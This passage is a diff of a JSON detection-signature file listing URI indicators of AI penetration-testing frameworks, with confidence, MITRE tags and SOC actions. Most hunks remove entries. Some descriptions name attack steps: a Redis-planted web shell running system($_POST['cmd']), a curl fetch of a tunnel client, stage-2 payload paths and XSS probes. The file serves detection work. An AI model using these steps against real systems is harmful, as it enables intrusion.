-      "noise_guard": "上游置信度=MEDIUM；建议结合频度与上下文狩猎核查",
-      "source_id": "threatdefence-agentic-iocs",
-      "source_url": "https://github.com/ASCIT31/Dark-Moon/blob/bb1b70cef54c01344e90b373d48bd9a7f91e5dfe/conf/agents/edge-proxy.md#L475",
-      "sources": [
-        "threatdefence-agentic-iocs"
-      ],
-      "extra": {
-        "actor": "DarkMoon operators",
-        "framework": "darkmoon",
-        "ioc_type": "uri_string",
-        "reported": "2026-11-22",
-        "reporter": "ThreatDefence review of the DarkMoon source code",
         "review_by": ""
       },
       "status": "ACTIVE",
@@ -1671,132 +871,6 @@
       "updated_at": "2026-12-29T11:16:48+08:00"
     },
     {
-      "fp_id": "AISIG-PATH-4BDDB8F2",
-      "entity_name": "hackingbuddygpt [uri_string]",
-      "category": "AI_PENTEST_TOOL",
-      "feature_type": "API_PATH",
-      "match_mode": "contains",
-      "pattern": "api_key=YourAPIKeyHere",
-      "log_sources": [
-        "WAF_ACCESS",
-        "API_GATEWAY",
-        "NDR_HTTP"
-      ],
-      "intent_tier": "DUAL_USE",
-      "confidence": "MEDIUM",
-      "fp_risk": "MEDIUM",
-      "mitre_attack": [
-        "T1595"
-      ],
-      "mitre_atlas": [
-        "AML.T0048"
-      ],
-      "soc_action": "HUNT",
-      "description": "Query parameter the hackingBuddyGPT WebAPITesting discovery code appends to an endpoint in its query step, sent with python-requests (usecases/web_api/detection_response_handler.py:413). A documentation placeholder, so a developer may send it too",
-      "noise_guard": "上游置信度=MEDIUM；建议结合频度与上下文狩猎核查",
-      "source_id": "threatdefence-agentic-iocs",
-      "source_url": "https://github.com/ipa-lab/hackingBuddyGPT/blob/e23d918592556f71b8e3b2ee152449e82fa14794/src/hackingBuddyGPT/usecases/web_api/detection_response_handler.py#L400-L428",
-      "sources": [
-        "threatdefence-agentic-iocs"
-      ],
-      "extra": {
-        "actor": "hackingBuddyGPT operators",
-        "framework": "hackingbuddygpt",
-        "ioc_type": "uri_string",
-        "reported": "2026-10-24",
-        "reporter": "ThreatDefence review of the hackingBuddyGPT source code",
-        "review_by": ""
-      },
-      "status": "ACTIVE",
-      "first_seen": "2026-12-29T11:16:50+08:00",
-      "last_verified": "2026-12-29T11:16:50+08:00",
-      "updated_at": "2026-12-29T11:16:50+08:00"
-    },
-    {
-      "fp_id": "AISIG-PATH-4D1D4F36",
-      "entity_name": "hackingbuddygpt [uri_string]",
-      "category": "AI_PENTEST_TOOL",
-      "feature_type": "API_PATH",
-      "match_mode": "contains",
-      "pattern": "/products/1/users/profile",
-      "log_sources": [
-        "WAF_ACCESS",
-        "API_GATEWAY",
-        "NDR_HTTP"
-      ],
-      "intent_tier": "DUAL_USE",
-      "confidence": "LOW",
-      "fp_risk": "HIGH",
-      "mitre_attack": [
-        "T1595"
-      ],
-      "mitre_atlas": [
-        "AML.T0048"
-      ],
-      "soc_action": "ENRICH",
-      "description": "Path requested by hackingBuddyGPT WebAPITesting: a missing comma joins '/products/{id}' and '/users/profile' in its common-path list and {id} becomes 1 (detection_response_handler.py:59-60,249). A real application may have this route",
-      "noise_guard": "上游置信度=LOW；建议结合频度与上下文狩猎核查",
-      "source_id": "threatdefence-agentic-iocs",
-      "source_url": "https://github.com/ipa-lab/hackingBuddyGPT/blob/e23d918592556f71b8e3b2ee152449e82fa14794/src/hackingBuddyGPT/usecases/web_api/detection_response_handler.py#L59-L60",
-      "sources": [
-        "threatdefence-agentic-iocs"
-      ],
-      "extra": {
-        "actor": "hackingBuddyGPT operators",
-        "framework": "hackingbuddygpt",
-        "ioc_type": "uri_string",
-        "reported": "2026-10-24",
-        "reporter": "ThreatDefence review of the hackingBuddyGPT source code",
-        "review_by": ""
-      },
-      "status": "ACTIVE",
-      "first_seen": "2026-12-29T11:16:50+08:00",
-      "last_verified": "2026-12-29T11:16:50+08:00",
-      "updated_at": "2026-12-29T11:16:50+08:00"
-    },
-    {
-      "fp_id": "AISIG-PATH-4D2AA7FB",
-      "entity_name": "nebula [uri_string]",
-      "category": "AI_PENTEST_TOOL",
-      "feature_type": "API_PATH",
-      "match_mode": "contains",
-      "pattern": "/api/v1/automation-processes/",
-      "log_sources": [
-        "WAF_ACCESS",
-        "API_GATEWAY",
-        "NDR_HTTP"
-      ],
-      "intent_tier": "DUAL_USE",
-      "confidence": "MEDIUM",
-      "fp_risk": "MEDIUM",
-      "mitre_attack": [
-        "T1595"
-      ],
-      "mitre_atlas": [
-        "AML.T0048"
-      ],
-      "soc_action": "HUNT",
-      "description": "Path prefix of Nebula's tool result callback: POST /api/v1/automation-processes/<uuid>/results with X-Nebula-Api-Key",
-      "noise_guard": "上游置信度=MEDIUM；建议结合频度与上下文狩猎核查",
-      "source_id": "threatdefence-agentic-iocs",
-      "source_url": "https://github.com/BerylliumSec/nebula/blob/409bf4f9f8b5d6e31ce952d58be72d9375224bba/src/nebula/v3/automation_runtime.py#L2026",
-      "sources": [
-        "threatdefence-agentic-iocs"
-      ],
-      "extra": {
-        "actor": "Nebula operators",
-        "framework": "nebula",
-        "ioc_type": "uri_string",
-        "reported": "2026-11-25",
-        "reporter": "ThreatDefence review of the Nebula source code",
-        "review_by": ""
-      },
-      "status": "ACTIVE",
-      "first_seen": "2026-12-29T11:16:50+08:00",
-      "last_verified": "2026-12-29T11:16:50+08:00",
-      "updated_at": "2026-12-29T11:16:50+08:00"
-    },
-    {
       "fp_id": "AISIG-PATH-4D6F45E4",
       "entity_name": "Framework probe markers and AI assistant file paths in the URL, and framework request headers (artex, hexstrike, cyberstrikeai)",
       "category": "AI_PENTEST_TOOL",
@@ -1853,48 +927,6 @@
       "first_seen": "2026-12-29T11:16:48+08:00",
       "last_verified": "2026-12-29T11:16:48+08:00",
       "updated_at": "2026-12-29T11:16:48+08:00"
-    },
-    {
-      "fp_id": "AISIG-PATH-508F0529",
-      "entity_name": "agentic-bug-hunter [uri_string]",
-      "category": "AI_PENTEST_TOOL",
-      "feature_type": "API_PATH",
-      "match_mode": "contains",
-      "pattern": "/saml-control-",
-      "log_sources": [
-        "WAF_ACCESS",
-        "API_GATEWAY",
-        "NDR_HTTP"
-      ],
-      "intent_tier": "DUAL_USE",
-      "confidence": "MEDIUM",
-      "fp_risk": "MEDIUM",
-      "mitre_attack": [
-        "T1595"
-      ],
-      "mitre_atlas": [
-        "AML.T0048"
-      ],
-      "soc_action": "HUNT",
-      "description": "Catch-all control path /saml-control-<number> its scanner requests before the SAML endpoint list",
-      "noise_guard": "上游置信度=MEDIUM；建议结合频度与上下文狩猎核查",
-      "source_id": "threatdefence-agentic-iocs",
-      "source_url": "https://github.com/awarexone/Agentic-Bug-Hunter/blob/82f4512ec432765297c36e6b3ef7dc3fe5a58be2/bughunter/tools/vuln_scanner.sh#L513-L515",
-      "sources": [
-        "threatdefence-agentic-iocs"
-      ],
-      "extra": {
-        "actor": "Agentic Bug Hunter operators",
-        "framework": "agentic-bug-hunter",
-        "ioc_type": "uri_string",
-        "reported": "2026-11-12",
-        "reporter": "ThreatDefence review of the Agentic Bug Hunter source code",
-        "review_by": ""
-      },
-      "status": "ACTIVE",
-      "first_seen": "2026-12-29T11:16:50+08:00",
-      "last_verified": "2026-12-29T11:16:50+08:00",
-      "updated_at": "2026-12-29T11:16:50+08:00"
     },
     {
       "fp_id": "AISIG-PATH-5114F272",
@@ -2123,175 +1155,6 @@
       "updated_at": "2026-12-29T11:16:50+08:00"
     },
     {
-      "fp_id": "AISIG-PATH-55A6A8A3",
-      "entity_name": "vigilo [uri_string]",
-      "category": "AI_PENTEST_TOOL",
-      "feature_type": "API_PATH",
-      "match_mode": "contains",
-      "pattern": "/vgl-",
-      "log_sources": [
-        "WAF_ACCESS",
-        "API_GATEWAY",
-        "NDR_HTTP"
-      ],
-      "intent_tier": "DUAL_USE",
-      "confidence": "LOW",
-      "fp_risk": "HIGH",
-      "mitre_attack": [
-        "T1595"
-      ],
-      "mitre_atlas": [
-        "AML.T0048"
-      ],
-      "soc_action": "ENRICH",
-      "description": "Prefix of Vigilo's grey-box soft-404 baseline path /vgl-<8 hex> at the site root. Only meaningful with the 8 hex characters",
-      "noise_guard": "短路径易误报，已自动降级为狩猎；上游置信度=LOW；建议结合频度与上下文狩猎核查",
-      "source_id": "threatdefence-agentic-iocs",
-      "source_url": "https://github.com/certeu/vigilo/blob/82c2d353abe6b6e639a958a3e719a8efb9f43ff3/src/greybox_web/tools/exposure.py#L134",
-      "sources": [
-        "threatdefence-agentic-iocs"
-      ],
-      "extra": {
-        "actor": "Vigilo operators",
-        "downgraded_reason": "short_path",
-        "framework": "vigilo",
-        "ioc_type": "uri_string",
-        "reported": "2026-11-25",
-        "reporter": "ThreatDefence review of the Vigilo source code",
-        "review_by": ""
-      },
-      "status": "ACTIVE",
-      "first_seen": "2026-12-29T11:16:50+08:00",
-      "last_verified": "2026-12-29T12:26:04+08:00",
-      "updated_at": "2026-12-29T12:26:04+08:00"
-    },
-    {
-      "fp_id": "AISIG-PATH-56882966",
-      "entity_name": "pentest-agent-suite [uri_string]",
-      "category": "AI_PENTEST_TOOL",
-      "feature_type": "API_PATH",
-      "match_mode": "contains",
-      "pattern": "testparam=xss",
-      "log_sources": [
-        "WAF_ACCESS",
-        "API_GATEWAY",
-        "NDR_HTTP"
-      ],
-      "intent_tier": "DUAL_USE",
-      "confidence": "MEDIUM",
-      "fp_risk": "MEDIUM",
-      "mitre_attack": [
-        "T1595"
-      ],
-      "mitre_atlas": [
-        "AML.T0048"
-      ],
-      "soc_action": "HUNT",
-      "description": "Reflection check of Pentest Agent Suite's /hunt skill: curl \"<url>&testparam=xss<unix time>\" on every crawled URL with a query string. From a prompt",
-      "noise_guard": "上游置信度=MEDIUM；建议结合频度与上下文狩猎核查",
-      "source_id": "threatdefence-agentic-iocs",
-      "source_url": "https://github.com/H-mmer/pentest-agents/blob/41d49b644e1bc0f3031819410fc5406918360c4e/.claude/skills/hunt/SKILL.md#L324-L325",
-      "sources": [
-        "threatdefence-agentic-iocs"
-      ],
-      "extra": {
-        "actor": "Pentest Agent Suite operators",
-        "framework": "pentest-agent-suite",
-        "ioc_type": "uri_string",
-        "reported": "2026-05-06",
-        "reporter": "ThreatDefence review of the Pentest Agent Suite source code",
-        "review_by": ""
-      },
-      "status": "ACTIVE",
-      "first_seen": "2026-12-29T11:16:50+08:00",
-      "last_verified": "2026-12-29T11:16:50+08:00",
-      "updated_at": "2026-12-29T11:16:50+08:00"
-    },
-    {
-      "fp_id": "AISIG-PATH-603778DB",
-      "entity_name": "virga [uri_string]",
-      "category": "AI_PENTEST_TOOL",
-      "feature_type": "API_PATH",
-      "match_mode": "contains",
-      "pattern": "/killswitch",
-      "log_sources": [
-        "WAF_ACCESS",
-        "API_GATEWAY",
-        "NDR_HTTP"
-      ],
-      "intent_tier": "DUAL_USE",
-      "confidence": "LOW",
-      "fp_risk": "HIGH",
-      "mitre_attack": [
-        "T1595"
-      ],
-      "mitre_atlas": [
-        "AML.T0048"
-      ],
-      "soc_action": "ENRICH",
-      "description": "Virga admin API route POST /api/sessions/<id>/killswitch (internal/server/server.go:229)",
-      "noise_guard": "上游置信度=LOW；建议结合频度与上下文狩猎核查",
-      "source_id": "threatdefence-agentic-iocs",
-      "source_url": "https://github.com/r74tech/virga/blob/43773ffea07dc2381cd6730de5521fbf4ceca069/internal/server/server.go#L229",
-      "sources": [
-        "threatdefence-agentic-iocs"
-      ],
-      "extra": {
-        "actor": "Virga operators",
-        "framework": "virga",
-        "ioc_type": "uri_string",
-        "reported": "2026-11-23",
-        "reporter": "ThreatDefence review of the Virga source code",
-        "review_by": ""
-      },
-      "status": "ACTIVE",
-      "first_seen": "2026-12-29T11:16:50+08:00",
-      "last_verified": "2026-12-29T11:16:50+08:00",
-      "updated_at": "2026-12-29T11:16:50+08:00"
-    },
-    {
-      "fp_id": "AISIG-PATH-60CFAF0B",
-      "entity_name": "breachweave [uri_string]",
-      "category": "AI_PENTEST_TOOL",
-      "feature_type": "API_PATH",
-      "match_mode": "contains",
-      "pattern": "/files/nps/npc_linux_amd64",
-      "log_sources": [
-        "WAF_ACCESS",
-        "API_GATEWAY",
-        "NDR_HTTP"
-      ],
-      "intent_tier": "DUAL_USE",
-      "confidence": "MEDIUM",
-      "fp_risk": "MEDIUM",
-      "mitre_attack": [
-        "T1595"
-      ],
-      "mitre_atlas": [
-        "AML.T0048"
-      ],
-      "soc_action": "HUNT",
-      "description": "Path BreachWeave's known-product-exploit skill fetches the Linux NPS client from on the operator's bridge (curl -o /tmp/npc)",
-      "noise_guard": "上游置信度=MEDIUM；建议结合频度与上下文狩猎核查",
-      "source_id": "threatdefence-agentic-iocs",
-      "source_url": "https://github.com/m-sec-org/BreachWeave/blob/bc2d9502a2625c5ef354adc30243bd091341cc51/packages/core/src/config/skills/builtin/known-product-exploit/SKILL.md#L153",
-      "sources": [
-        "threatdefence-agentic-iocs"
-      ],
-      "extra": {
-        "actor": "BreachWeave operators",
-        "framework": "breachweave",
-        "ioc_type": "uri_string",
-        "reported": "2026-10-09",
-        "reporter": "ThreatDefence review of the BreachWeave source code",
-        "review_by": ""
-      },
-      "status": "ACTIVE",
-      "first_seen": "2026-12-29T11:16:50+08:00",
-      "last_verified": "2026-12-29T11:16:50+08:00",
-      "updated_at": "2026-12-29T11:16:50+08:00"
-    },
-    {
       "fp_id": "AISIG-PATH-6804B7CC",
       "entity_name": "Framework probe markers and AI assistant file paths in the URL, and framework request headers (artex, hexstrike, cyberstrikeai)",
       "category": "AI_PENTEST_TOOL",
@@ -2494,97 +1357,6 @@
       "updated_at": "2026-12-29T11:16:50+08:00"
     },
     {
-      "fp_id": "AISIG-PATH-6C0B05BC",
-      "entity_name": "WSUS administration and sync web services requested from the internet (cairn)",
-      "category": "AI_PENTEST_TOOL",
-      "feature_type": "API_PATH",
-      "match_mode": "contains",
-      "pattern": "/apiremoting30/webservice.asmx",
-      "log_sources": [
-        "WAF_ACCESS",
-        "API_GATEWAY"
-      ],
-      "intent_tier": "DUAL_USE",
-      "confidence": "MEDIUM",
-      "fp_risk": "MEDIUM",
-      "mitre_attack": [
-        "T1595",
-        "T1190"
-      ],
-      "mitre_atlas": [
-        "AML.T0048"
-      ],
-      "soc_action": "ALERT",
-      "description": "ThreatDefence WAF 签名组 `wsus-from-internet`（tier=opt-in, op=contains, nocase=True, boundary=False）。",
-      "noise_guard": "WAF 处置等级=opt-in；可选加固规则，需确认业务不依赖后再启用阻断",
-      "source_id": "threatdefence-waf-signatures",
-      "source_url": "https://raw.githubusercontent.com/ThreatDefence/agentic-attack-detections/main/waf/signatures.yaml",
-      "sources": [
-        "threatdefence-waf-signatures"
-      ],
-      "extra": {
-        "boundary": false,
-        "downgraded_reason": "waf_opt_in",
-        "frameworks": [
-          "cairn"
-        ],
-        "nocase": true,
-        "op": "contains",
-        "suricata_sids": [
-          "3801040"
-        ],
-        "waf_field": "uri",
-        "waf_group": "wsus-from-internet",
-        "waf_tier": "opt-in"
-      },
-      "status": "ACTIVE",
-      "first_seen": "2026-12-29T11:16:48+08:00",
-      "last_verified": "2026-12-29T12:26:04+08:00",
-      "updated_at": "2026-12-29T12:26:04+08:00"
-    },
-    {
-      "fp_id": "AISIG-PATH-6C134415",
-      "entity_name": "virga [uri_string]",
-      "category": "AI_PENTEST_TOOL",
-      "feature_type": "API_PATH",
-      "match_mode": "contains",
-      "pattern": "/api/updates/stage2",
-      "log_sources": [
-        "WAF_ACCESS",
-        "API_GATEWAY",
-        "NDR_HTTP"
-      ],
-      "intent_tier": "DUAL_USE",
-      "confidence": "MEDIUM",
-      "fp_risk": "MEDIUM",
-      "mitre_attack": [
-        "T1595"
-      ],
-      "mitre_atlas": [
-        "AML.T0048"
-      ],
-      "soc_action": "HUNT",
-      "description": "Virga listener stage 2 download: <uri_path>/stage2 with the default uri_path (internal/server/listener/http.go:117)",
-      "noise_guard": "上游置信度=MEDIUM；建议结合频度与上下文狩猎核查",
-      "source_id": "threatdefence-agentic-iocs",
-      "source_url": "https://github.com/r74tech/virga/blob/43773ffea07dc2381cd6730de5521fbf4ceca069/internal/server/listener/http.go#L117",
-      "sources": [
-        "threatdefence-agentic-iocs"
-      ],
-      "extra": {
-        "actor": "Virga operators",
-        "framework": "virga",
-        "ioc_type": "uri_string",
-        "reported": "2026-11-23",
-        "reporter": "ThreatDefence review of the Virga source code",
-        "review_by": ""
-      },
-      "status": "ACTIVE",
-      "first_seen": "2026-12-29T11:16:50+08:00",
-      "last_verified": "2026-12-29T11:16:50+08:00",
-      "updated_at": "2026-12-29T11:16:50+08:00"
-    },
-    {
       "fp_id": "AISIG-PATH-6D4E2104",
       "entity_name": "clpz [uri_string]",
       "category": "AI_PENTEST_TOOL",
@@ -2748,181 +1520,6 @@
       "updated_at": "2026-12-29T11:16:50+08:00"
     },
     {
-      "fp_id": "AISIG-PATH-7E6186D3",
-      "entity_name": "WSUS administration and sync web services requested from the internet (cairn)",
-      "category": "AI_PENTEST_TOOL",
-      "feature_type": "API_PATH",
-      "match_mode": "contains",
-      "pattern": "/serversyncwebservice/serversyncwebservice.asmx",
-      "log_sources": [
-        "WAF_ACCESS",
-        "API_GATEWAY"
-      ],
-      "intent_tier": "DUAL_USE",
-      "confidence": "MEDIUM",
-      "fp_risk": "MEDIUM",
-      "mitre_attack": [
-        "T1595",
-        "T1190"
-      ],
-      "mitre_atlas": [
-        "AML.T0048"
-      ],
-      "soc_action": "ALERT",
-      "description": "ThreatDefence WAF 签名组 `wsus-from-internet`（tier=opt-in, op=contains, nocase=True, boundary=False）。",
-      "noise_guard": "WAF 处置等级=opt-in；可选加固规则，需确认业务不依赖后再启用阻断",
-      "source_id": "threatdefence-waf-signatures",
-      "source_url": "https://raw.githubusercontent.com/ThreatDefence/agentic-attack-detections/main/waf/signatures.yaml",
-      "sources": [
-        "threatdefence-waf-signatures"
-      ],
-      "extra": {
-        "boundary": false,
-        "downgraded_reason": "waf_opt_in",
-        "frameworks": [
-          "cairn"
-        ],
-        "nocase": true,
-        "op": "contains",
-        "suricata_sids": [
-          "3801040"
-        ],
-        "waf_field": "uri",
-        "waf_group": "wsus-from-internet",
-        "waf_tier": "opt-in"
-      },
-      "status": "ACTIVE",
-      "first_seen": "2026-12-29T11:16:48+08:00",
-      "last_verified": "2026-12-29T12:26:04+08:00",
-      "updated_at": "2026-12-29T12:26:04+08:00"
-    },
-    {
-      "fp_id": "AISIG-PATH-81951BBA",
-      "entity_name": "virga [uri_string]",
-      "category": "AI_PENTEST_TOOL",
-      "feature_type": "API_PATH",
-      "match_mode": "contains",
-      "pattern": "/api/forest",
-      "log_sources": [
-        "WAF_ACCESS",
-        "API_GATEWAY",
-        "NDR_HTTP"
-      ],
-      "intent_tier": "DUAL_USE",
-      "confidence": "LOW",
-      "fp_risk": "HIGH",
-      "mitre_attack": [
-        "T1595"
-      ],
-      "mitre_atlas": [
-        "AML.T0048"
-      ],
-      "soc_action": "ENRICH",
-      "description": "Virga admin API network map (no authentication; internal/server/server.go:243)",
-      "noise_guard": "上游置信度=LOW；建议结合频度与上下文狩猎核查",
-      "source_id": "threatdefence-agentic-iocs",
-      "source_url": "https://github.com/r74tech/virga/blob/43773ffea07dc2381cd6730de5521fbf4ceca069/internal/server/server.go#L243",
-      "sources": [
-        "threatdefence-agentic-iocs"
-      ],
-      "extra": {
-        "actor": "Virga operators",
-        "framework": "virga",
-        "ioc_type": "uri_string",
-        "reported": "2026-11-23",
-        "reporter": "ThreatDefence review of the Virga source code",
-        "review_by": ""
-      },
-      "status": "ACTIVE",
-      "first_seen": "2026-12-29T11:16:50+08:00",
-      "last_verified": "2026-12-29T11:16:50+08:00",
-      "updated_at": "2026-12-29T11:16:50+08:00"
-    },
-    {
-      "fp_id": "AISIG-PATH-81A7BF72",
-      "entity_name": "nyxstrike [uri_string]",
-      "category": "AI_PENTEST_TOOL",
-      "feature_type": "API_PATH",
-      "match_mode": "contains",
-      "pattern": "xssTest123",
-      "log_sources": [
-        "WAF_ACCESS",
-        "API_GATEWAY",
-        "NDR_HTTP"
-      ],
-      "intent_tier": "DUAL_USE",
-      "confidence": "MEDIUM",
-      "fp_risk": "MEDIUM",
-      "mitre_attack": [
-        "T1595"
-      ],
-      "mitre_atlas": [
-        "AML.T0048"
-      ],
-      "soc_action": "HUNT",
-      "description": "NyxStrike browser agent reflection probe value in query strings",
-      "noise_guard": "上游置信度=MEDIUM；建议结合频度与上下文狩猎核查",
-      "source_id": "threatdefence-agentic-iocs",
-      "source_url": "https://github.com/CommonHuman-Lab/nyxstrike/blob/3ac74499b8d77785d1b496791a4aab32a253a9cb/backend/server_api/web_framework/browser_agent.py#L238",
-      "sources": [
-        "threatdefence-agentic-iocs"
-      ],
-      "extra": {
-        "actor": "NyxStrike operators",
-        "framework": "nyxstrike",
-        "ioc_type": "uri_string",
-        "reported": "2026-08-20",
-        "reporter": "ThreatDefence review of the NyxStrike source code",
-        "review_by": ""
-      },
-      "status": "ACTIVE",
-      "first_seen": "2026-12-29T11:16:50+08:00",
-      "last_verified": "2026-12-29T11:16:50+08:00",
-      "updated_at": "2026-12-29T11:16:50+08:00"
-    },
-    {
-      "fp_id": "AISIG-PATH-82733883",
-      "entity_name": "virga [uri_string]",
-      "category": "AI_PENTEST_TOOL",
-      "feature_type": "API_PATH",
-      "match_mode": "contains",
-      "pattern": "/mcp/events",
-      "log_sources": [
-        "WAF_ACCESS",
-        "API_GATEWAY",
-        "NDR_HTTP"
-      ],
-      "intent_tier": "DUAL_USE",
-      "confidence": "LOW",
-      "fp_risk": "HIGH",
-      "mitre_attack": [
-        "T1595"
-      ],
-      "mitre_atlas": [
-        "AML.T0048"
-      ],
-      "soc_action": "ENRICH",
-      "description": "Stream path of Virga's unauthenticated MCP SSE server on 8444 (sse_base_path /mcp plus /events, internal/server/mcp/sse/server.go:37)",
-      "noise_guard": "上游置信度=LOW；建议结合频度与上下文狩猎核查",
-      "source_id": "threatdefence-agentic-iocs",
-      "source_url": "https://github.com/r74tech/virga/blob/43773ffea07dc2381cd6730de5521fbf4ceca069/internal/server/mcp/sse/server.go#L37",
-      "sources": [
-        "threatdefence-agentic-iocs"
-      ],
-      "extra": {
-        "actor": "Virga operators",
-        "framework": "virga",
-        "ioc_type": "uri_string",
-        "reported": "2026-11-23",
-        "reporter": "ThreatDefence review of the Virga source code",
-        "review_by": ""
-      },
-      "status": "ACTIVE",
-      "first_seen": "2026-12-29T11:16:50+08:00",
-      "last_verified": "2026-12-29T11:16:50+08:00",
-      "updated_at": "2026-12-29T11:16:50+08:00"
-    },
-    {
       "fp_id": "AISIG-PATH-8365B00B",
       "entity_name": "Framework probe markers and AI assistant file paths in the URL, and framework request headers (artex, hexstrike, cyberstrikeai)",
       "category": "AI_PENTEST_TOOL",
@@ -3015,48 +1612,6 @@
         "ioc_type": "uri_string",
         "reported": "2026-12-23",
         "reporter": "Private incident response",
-        "review_by": ""
-      },
-      "status": "ACTIVE",
-      "first_seen": "2026-12-29T11:16:50+08:00",
-      "last_verified": "2026-12-29T11:16:50+08:00",
-      "updated_at": "2026-12-29T11:16:50+08:00"
-    },
-    {
-      "fp_id": "AISIG-PATH-86ADEF39",
-      "entity_name": "echidna [uri_string]",
-      "category": "AI_PENTEST_TOOL",
-      "feature_type": "API_PATH",
-      "match_mode": "contains",
-      "pattern": "/shell/env",
-      "log_sources": [
-        "WAF_ACCESS",
-        "API_GATEWAY",
-        "NDR_HTTP"
-      ],
-      "intent_tier": "DUAL_USE",
-      "confidence": "LOW",
-      "fp_risk": "HIGH",
-      "mitre_attack": [
-        "T1595"
-      ],
-      "mitre_atlas": [
-        "AML.T0048"
-      ],
-      "soc_action": "ENRICH",
-      "description": "Echidna API path /terminals/<n>/shell/env, answered with {\"currenthost\":...,\"currentcommand\":...} (server/api_server/routes/shell.js:484-487); the command path is /terminals/<n>/shell. Context only",
-      "noise_guard": "上游置信度=LOW；建议结合频度与上下文狩猎核查",
-      "source_id": "threatdefence-agentic-iocs",
-      "source_url": "https://github.com/Echidna-Pentest/Echidna/blob/711128bdcfa0b77eb9060b84a21d3c8f4973cbfd/server/api_server/routes/shell.js#L471-L487",
-      "sources": [
-        "threatdefence-agentic-iocs"
-      ],
-      "extra": {
-        "actor": "Echidna operators",
-        "framework": "echidna",
-        "ioc_type": "uri_string",
-        "reported": "2025-08-24",
-        "reporter": "ThreatDefence review of the Echidna source code",
         "review_by": ""
       },
       "status": "ACTIVE",
@@ -3181,48 +1736,6 @@
       "updated_at": "2026-12-29T11:16:48+08:00"
     },
     {
-      "fp_id": "AISIG-PATH-8E2E8E2B",
-      "entity_name": "decepticon [uri_string]",
-      "category": "AI_PENTEST_TOOL",
-      "feature_type": "API_PATH",
-      "match_mode": "contains",
-      "pattern": "/_decepticon/",
-      "log_sources": [
-        "WAF_ACCESS",
-        "API_GATEWAY",
-        "NDR_HTTP"
-      ],
-      "intent_tier": "DUAL_USE",
-      "confidence": "MEDIUM",
-      "fp_risk": "MEDIUM",
-      "mitre_attack": [
-        "T1595"
-      ],
-      "mitre_atlas": [
-        "AML.T0048"
-      ],
-      "soc_action": "HUNT",
-      "description": "Route prefix of Decepticon's routes on its LangGraph server (port 2024): /_decepticon/bundles, /_decepticon/roe/validate, /_decepticon/roles/<role>/purpose. No authentication on langgraph dev",
-      "noise_guard": "上游置信度=MEDIUM；建议结合频度与上下文狩猎核查",
-      "source_id": "threatdefence-agentic-iocs",
-      "source_url": "https://github.com/BitterSecurity/Decepticon/blob/6b15092d2e0b41f2ef5af79a16333582cc3fb353/packages/decepticon/decepticon/server/operator_contracts.py#L13",
-      "sources": [
-        "threatdefence-agentic-iocs"
-      ],
-      "extra": {
-        "actor": "Decepticon operators",
-        "framework": "decepticon",
-        "ioc_type": "uri_string",
-        "reported": "2026-11-20",
-        "reporter": "ThreatDefence review of the Decepticon source code",
-        "review_by": ""
-      },
-      "status": "ACTIVE",
-      "first_seen": "2026-12-29T11:16:50+08:00",
-      "last_verified": "2026-12-29T11:16:50+08:00",
-      "updated_at": "2026-12-29T11:16:50+08:00"
-    },
-    {
       "fp_id": "AISIG-PATH-918DC68B",
       "entity_name": "Framework probe markers and AI assistant file paths in the URL, and framework request headers (artex, hexstrike, cyberstrikeai)",
       "category": "AI_PENTEST_TOOL",
@@ -3281,132 +1794,6 @@
       "updated_at": "2026-12-29T11:16:48+08:00"
     },
     {
-      "fp_id": "AISIG-PATH-96B4E07F",
-      "entity_name": "pentest-copilot [uri_string]",
-      "category": "AI_PENTEST_TOOL",
-      "feature_type": "API_PATH",
-      "match_mode": "contains",
-      "pattern": "/auth/registration-status",
-      "log_sources": [
-        "WAF_ACCESS",
-        "API_GATEWAY",
-        "NDR_HTTP"
-      ],
-      "intent_tier": "DUAL_USE",
-      "confidence": "MEDIUM",
-      "fp_risk": "MEDIUM",
-      "mitre_attack": [
-        "T1595"
-      ],
-      "mitre_atlas": [
-        "AML.T0048"
-      ],
-      "soc_action": "HUNT",
-      "description": "Unauthenticated console API call GET /api/auth/registration-status, answering {\"registrationOpen\":true} until the first account registers; true means anyone can claim the install (route in backend/src/routes/auth.routes.ts:24)",
-      "noise_guard": "上游置信度=MEDIUM；建议结合频度与上下文狩猎核查",
-      "source_id": "threatdefence-agentic-iocs",
-      "source_url": "https://github.com/bugbasesecurity/pentest-copilot/blob/cd512edd037a32ddb1df3caf2672915bd555daec/frontend/src/services/auth.service.js#L23",
-      "sources": [
-        "threatdefence-agentic-iocs"
-      ],
-      "extra": {
-        "actor": "Pentest Copilot operators",
-        "framework": "pentest-copilot",
-        "ioc_type": "uri_string",
-        "reported": "2026-08-14",
-        "reporter": "ThreatDefence review of the Pentest Copilot source code",
-        "review_by": ""
-      },
-      "status": "ACTIVE",
-      "first_seen": "2026-12-29T11:16:50+08:00",
-      "last_verified": "2026-12-29T11:16:50+08:00",
-      "updated_at": "2026-12-29T11:16:50+08:00"
-    },
-    {
-      "fp_id": "AISIG-PATH-9E3B3830",
-      "entity_name": "breachweave [uri_string]",
-      "category": "AI_PENTEST_TOOL",
-      "feature_type": "API_PATH",
-      "match_mode": "contains",
-      "pattern": "/redis_exec.php",
-      "log_sources": [
-        "WAF_ACCESS",
-        "API_GATEWAY",
-        "NDR_HTTP"
-      ],
-      "intent_tier": "DUAL_USE",
-      "confidence": "MEDIUM",
-      "fp_risk": "MEDIUM",
-      "mitre_attack": [
-        "T1595"
-      ],
-      "mitre_atlas": [
-        "AML.T0048"
-      ],
-      "soc_action": "HUNT",
-      "description": "Command page BreachWeave's redis-webroot-rce skill writes into a web root through Redis (system($_POST['cmd']))",
-      "noise_guard": "上游置信度=MEDIUM；建议结合频度与上下文狩猎核查",
-      "source_id": "threatdefence-agentic-iocs",
-      "source_url": "https://github.com/m-sec-org/BreachWeave/blob/bc2d9502a2625c5ef354adc30243bd091341cc51/packages/core/src/config/skills/builtin/redis-webroot-rce/SKILL.md#L127",
-      "sources": [
-        "threatdefence-agentic-iocs"
-      ],
-      "extra": {
-        "actor": "BreachWeave operators",
-        "framework": "breachweave",
-        "ioc_type": "uri_string",
-        "reported": "2026-10-09",
-        "reporter": "ThreatDefence review of the BreachWeave source code",
-        "review_by": ""
-      },
-      "status": "ACTIVE",
-      "first_seen": "2026-12-29T11:16:50+08:00",
-      "last_verified": "2026-12-29T11:16:50+08:00",
-      "updated_at": "2026-12-29T11:16:50+08:00"
-    },
-    {
-      "fp_id": "AISIG-PATH-9F33273C",
-      "entity_name": "raptor [uri_string]",
-      "category": "AI_PENTEST_TOOL",
-      "feature_type": "API_PATH",
-      "match_mode": "contains",
-      "pattern": "raptorcb=",
-      "log_sources": [
-        "WAF_ACCESS",
-        "API_GATEWAY",
-        "NDR_HTTP"
-      ],
-      "intent_tier": "DUAL_USE",
